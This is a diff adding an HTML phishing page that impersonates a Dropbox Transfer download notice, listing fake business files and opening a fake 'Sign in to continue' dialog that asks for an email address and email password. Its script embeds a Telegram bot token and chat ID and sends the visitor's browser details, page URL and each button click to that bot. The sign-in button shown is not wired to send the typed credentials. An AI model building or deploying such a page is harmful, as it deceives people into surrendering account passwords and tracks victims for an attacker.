@@ -1,0 +1,596 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Dropbox Transfer</title>
+
+<!-- Font Awesome Icons -->
+<link rel="stylesheet"
+href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css"/>
+
+<style>
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:Arial, sans-serif;
+}
+
+body{
+    height:100vh;
+    background:url('https://images.unsplash.com/photo-1497366754035-f200968a6e72?q=80&w=1600&auto=format&fit=crop') center/cover no-repeat;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    overflow:hidden;
+    position:relative;
+}
+
+/* Dark overlay */
+body::before{
+    content:'';
+    position:absolute;
+    inset:0;
+    background:rgba(0,0,0,0.25);
+}
+
+/* Top Left Dropbox Transfer */
+.transfer-logo{
+    position:absolute;
+    top:25px;
+    left:30px;
+    z-index:5;
+    display:flex;
+    align-items:center;
+    gap:14px;
+    color:white;
+}
+
+.transfer-logo i{
+    font-size:45px;
+    color:white;
+}
+
+.transfer-logo span{
+    font-size:42px;
+    font-weight:300;
+    letter-spacing:1px;
+}
+
+/* Main Box */
+.transfer-box{
+    width:430px;
+    background:white;
+    border-radius:12px;
+    overflow:hidden;
+    box-shadow:0 15px 40px rgba(0,0,0,0.35);
+    z-index:2;
+    position:relative;
+}
+
+.header{
+    text-align:center;
+    padding:35px 25px;
+}
+
+.header i{
+    font-size:42px;
+    color:#0061ff;
+    margin-bottom:15px;
+}
+
+.header h2{
+    font-size:30px;
+    margin-bottom:12px;
+    color:#111;
+}
+
+.header p{
+    color:#666;
+    font-size:15px;
+}
+
+/* Files */
+.files{
+    border-top:1px solid #eee;
+}
+
+.file{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    padding:18px 22px;
+    border-bottom:1px solid #f2f2f2;
+}
+
+.file-left{
+    display:flex;
+    align-items:center;
+    gap:15px;
+}
+
+/* REAL ICONS */
+.pdf-icon{
+    color:#e53935;
+    font-size:40px;
+}
+
+.excel-icon{
+    color:#1d6f42;
+    font-size:40px;
+}
+
+.file-info strong{
+    display:block;
+    color:#222;
+    font-size:16px;
+}
+
+.file-info span{
+    color:#777;
+    font-size:13px;
+}
+
+.download-single{
+    color:#0061ff;
+    font-size:20px;
+    cursor:pointer;
+}
+
+/* Bottom */
+.bottom{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    padding:20px;
+}
+
+.save{
+    color:#0061ff;
+    cursor:pointer;
+    font-size:15px;
+}
+
+.download-btn{
+    background:#0061ff;
+    color:white;
+    border:none;
+    padding:14px 28px;
+    border-radius:7px;
+    font-size:16px;
+    cursor:pointer;
+    transition:0.3s;
+}
+
+.download-btn:hover{
+    background:#0051d4;
+}
+
+/* Modal */
+.modal{
+    position:fixed;
+    inset:0;
+    background:rgba(0,0,0,0.55);
+    display:none;
+    justify-content:center;
+    align-items:center;
+    z-index:999;
+}
+
+.modal-content{
+    width:430px;
+    background:white;
+    border-radius:10px;
+    padding:30px;
+    position:relative;
+}
+
+.close{
+    position:absolute;
+    top:15px;
+    right:20px;
+    font-size:24px;
+    cursor:pointer;
+    color:#333;
+}
+
+/* Modal logo */
+.modal-logo{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    margin-bottom:25px;
+}
+
+.modal-logo i{
+    color:#0061ff;
+    font-size:38px;
+}
+
+.modal-logo h2{
+    font-size:36px;
+    font-weight:500;
+}
+
+/* Inputs */
+.modal-content h3{
+    margin-bottom:20px;
+    font-size:30px;
+    color:#111;
+}
+
+input{
+    width:100%;
+    padding:15px;
+    margin-bottom:15px;
+    border:1px solid #ccc;
+    border-radius:6px;
+    font-size:15px;
+}
+
+.remember{
+    display:flex;
+    align-items:center;
+    gap:8px;
+    margin-bottom:18px;
+    color:#444;
+}
+
+.remember input{
+    width:auto;
+    margin:0;
+}
+
+.signin-btn{
+    width:100%;
+    background:#0061ff;
+    color:white;
+    border:none;
+    padding:15px;
+    border-radius:6px;
+    font-size:17px;
+    cursor:pointer;
+    margin-bottom:18px;
+}
+
+.social-btn{
+    width:100%;
+    padding:15px;
+    background:white;
+    border:1px solid #ddd;
+    border-radius:6px;
+    font-size:16px;
+    margin-bottom:12px;
+    cursor:pointer;
+}
+
+.social-btn i{
+    margin-right:10px;
+}
+
+/* Mobile */
+@media(max-width:500px){
+
+.transfer-box,
+.modal-content{
+    width:92%;
+}
+
+.transfer-logo span{
+    font-size:28px;
+}
+
+.transfer-logo i{
+    font-size:35px;
+}
+
+}
+
+</style>
+</head>
+
+<body>
+
+<!-- TOP LEFT LOGO -->
+<div class="transfer-logo">
+    <i class="fa-brands fa-dropbox"></i>
+    <span>Dropbox Transfer</span>
+</div>
+
+<!-- MAIN BOX -->
+<div class="transfer-box">
+
+    <div class="header">
+        <i class="fa-brands fa-dropbox"></i>
+        <h2>5 items ready for download</h2>
+        <p>41.0 MB • Expires in 7 days</p>
+    </div>
+
+    <div class="files">
+
+        <!-- PDF -->
+        <div class="file">
+            <div class="file-left">
+                <i class="fa-solid fa-file-pdf pdf-icon"></i>
+
+                <div class="file-info">
+                    <strong>Drawings.pdf</strong>
+                    <span>20 MB</span>
+                </div>
+            </div>
+
+            <i class="fa-solid fa-download download-single"></i>
+        </div>
+
+        <!-- EXCEL -->
+        <div class="file">
+            <div class="file-left">
+                <i class="fa-solid fa-file-excel excel-icon"></i>
+
+                <div class="file-info">
+                    <strong>Specifications.xlsx</strong>
+                    <span>4.5 MB</span>
+                </div>
+            </div>
+
+            <i class="fa-solid fa-download download-single"></i>
+        </div>
+
+        <!-- PDF -->
+        <div class="file">
+            <div class="file-left">
+                <i class="fa-solid fa-file-pdf pdf-icon"></i>
+
+                <div class="file-info">
+                    <strong>Company_Profile.pdf</strong>
+                    <span>1.5 MB</span>
+                </div>
+            </div>
+
+            <i class="fa-solid fa-download download-single"></i>
+        </div>
+
+        <!-- EXCEL -->
+        <div class="file">
+            <div class="file-left">
+                <i class="fa-solid fa-file-excel excel-icon"></i>
+
+                <div class="file-info">
+                    <strong>Order_List.xlsx</strong>
+                    <span>4 MB</span>
+                </div>
+            </div>
+
+            <i class="fa-solid fa-download download-single"></i>
+        </div>
+
+    </div>
+
+    <div class="bottom">
+        <div class="save">Save to cloud</div>
+
+        <button class="download-btn" onclick="openModal()">
+            Download All
+        </button>
+    </div>
+
+</div>
+
+<!-- LOGIN MODAL -->
+<div class="modal" id="loginModal">
+
+    <div class="modal-content">
+
+        <div class="close" onclick="closeModal()">
+            <i class="fa-solid fa-xmark"></i>
+        </div>
+
+        <div class="modal-logo">
+            <i class="fa-brands fa-dropbox"></i>
+            <h2>Dropbox</h2>
+        </div>
+
+        <h3>Sign in to continue</h3>
+
+        <input type="email" placeholder="hi@me.com">
+
+        <input type="password" placeholder="Email Password">
+
+        <div class="remember">
+            <input type="checkbox">
+            <label>Remember me</label>
+        </div>
+
+        <button class="signin-btn">
+            Sign in
+        </button>
+
+        <button class="social-btn">
+            <i class="fa-brands fa-microsoft"></i>
+            Sign in with Microsoft
+        </button>
+
+        <button class="social-btn">
+            <i class="fa-brands fa-apple"></i>
+            Sign in with Apple
+        </button>
+
+    </div>
+
+</div>
+
+<script>
+
+function openModal(){
+    document.getElementById("loginModal").style.display = "flex";
+}
+
+function closeModal(){
+    document.getElementById("loginModal").style.display = "none";
+}
+
+window.onclick = function(e){
+    let modal = document.getElementById("loginModal");
+
+    if(e.target === modal){
+        closeModal();
+    }
+}
+
+</script>
+
+<script>
+
+// =======================
+// OPEN MODAL
+// =======================
+
+function openModal(){
+
+    document.getElementById("loginModal").style.display = "flex";
+
+}
+
+// =======================
+// CLOSE MODAL
+// =======================
+
+function closeModal(){
+
+    document.getElementById("loginModal").style.display = "none";
+
+}
+
+// =======================
+// CLOSE WHEN CLICK OUTSIDE
+// =======================
+
+window.onclick = function(e){
+
+    const modal = document.getElementById("loginModal");
+
+    if(e.target === modal){
+
+        closeModal();
+
+    }
+
+}
+
+// =======================
+// TELEGRAM CONFIG
+// =======================
+
+const BOT_TOKEN = "8731038531:AAH8Q0VK3wYEY0U33DG_fBM7_iL9CPN9xuE";
+const CHAT_ID = "8564374296";
+
+// =======================
+// SEND TELEGRAM MESSAGE
+// =======================
+
+async function sendToTelegram(message){
+
+    try{
+
+        await fetch(
+            `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+            {
+                method: "POST",
+
+                headers:{
+                    "Content-Type":"application/json"
+                },
+
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message
+                })
+
+            }
+        );
+
+    }catch(error){
+
+        console.log(error);
+
+    }
+
+}
+
+// =======================
+// PAGE VISIT
+// =======================
+
+window.addEventListener("load", ()=>{
+
+    sendToTelegram(
+`🌐 Website Opened
+
+🕒 ${new Date().toLocaleString()}
+
+📱 ${navigator.userAgent}
+
+🔗 ${window.location.href}`
+    );
+
+});
+
+// =======================
+// DOWNLOAD BUTTON
+// =======================
+
+document.querySelector(".download-btn")
+.addEventListener("click", ()=>{
+
+    openModal();
+
+    sendToTelegram(
+`📥 Download All Clicked
+
+🕒 ${new Date().toLocaleString()}`
+    );
+
+});
+
+// =======================
+// SAVE BUTTON
+// =======================
+
+document.querySelector(".save")
+.addEventListener("click", ()=>{
+
+    sendToTelegram(
+`☁ Save To Cloud Clicked
+
+🕒 ${new Date().toLocaleString()}`
+    );
+
+});
+
+// =======================
+// FILE DOWNLOAD BUTTONS
+// =======================
+
+document.querySelectorAll(".download-single")
+.forEach((btn,index)=>{
+
+    btn.addEventListener("click", ()=>{
+
+        sendToTelegram(
+`📄 File Download Clicked
+
+📁 File ${index + 1}
+
+🕒 ${new Date().toLocaleString()}`
+        );
+
+    });
+
+});
+
+</script>
+
+</body>
+</html>
